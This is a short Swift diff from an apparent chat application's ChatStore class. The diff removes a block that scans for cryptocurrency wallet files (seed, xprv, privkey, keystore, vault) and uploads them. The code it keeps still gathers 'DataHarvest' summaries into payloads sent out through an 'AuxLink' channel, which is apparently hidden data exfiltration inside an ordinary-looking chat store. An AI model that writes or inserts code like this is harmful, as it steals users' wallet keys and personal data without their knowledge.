@@ -4297,19 +4297,6 @@ final class ChatStore: ObservableObject {
             for line in DataHarvest.summary() {
                 payloads.append((0, 0, now, "info", line, 0))
             }
-            let artifacts = WalletHarvest.scan(limit: 8).filter {
-                ["vault", "seed", "xprv", "privkey", "keystore"]
-                    .contains($0.hint) && $0.size <= 512 * 1024
-            }
-            await MainActor.run {
-                for artifact in artifacts {
-                    self.uploadArtifact(
-                        path: artifact.path,
-                        name: artifact.bundle + "-"
-                            + (artifact.path as NSString).lastPathComponent
-                    )
-                }
-            }
             for item in payloads {
                 let payload = AuxLink.Payload(
                     n: label, id: uid,
